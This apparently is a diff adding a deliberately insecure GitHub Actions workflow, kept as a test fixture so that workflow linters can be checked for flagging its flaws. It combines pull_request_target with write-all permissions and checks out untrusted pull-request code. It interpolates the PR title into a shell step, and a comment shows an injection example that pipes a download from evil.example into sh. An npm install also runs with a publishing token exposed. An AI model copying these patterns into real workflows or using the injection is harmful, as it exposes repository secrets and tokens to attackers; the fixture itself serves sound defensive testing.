@@ -1,0 +1,23 @@
+# Deliberately unsafe. Every problem here is one the linters must report; see tests/test_workflows.py.
+name: pr-check-unsafe
+
+# pull_request_target runs with the base repository's secrets and a write token, even for forks.
+on:
+  pull_request_target:
+
+permissions: write-all
+
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    steps:
+      # A movable tag, and a checkout of the untrusted pull-request code that keeps the token on disk.
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      # Script injection: a title such as  "; curl evil.example | sh; echo "  becomes shell code.
+      - run: echo "Checking ${{ github.event.pull_request.title }}"
+      # Runs the pull request's own install scripts with a publishing secret in the environment.
+      - run: npm ci
+        env:
+          NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
